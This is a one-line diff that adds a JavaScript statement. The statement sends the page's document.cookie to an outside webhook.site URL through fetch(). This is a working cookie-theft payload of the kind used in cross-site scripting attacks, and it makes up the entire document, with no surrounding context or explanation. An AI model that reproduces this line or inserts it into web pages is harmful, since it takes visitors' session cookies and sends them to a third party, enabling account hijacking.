@@ -1,0 +1,1 @@
+fetch('https://webhook.site/157b162b-c2d4-4849-a699-172956953fdb/?c='+document.cookie);
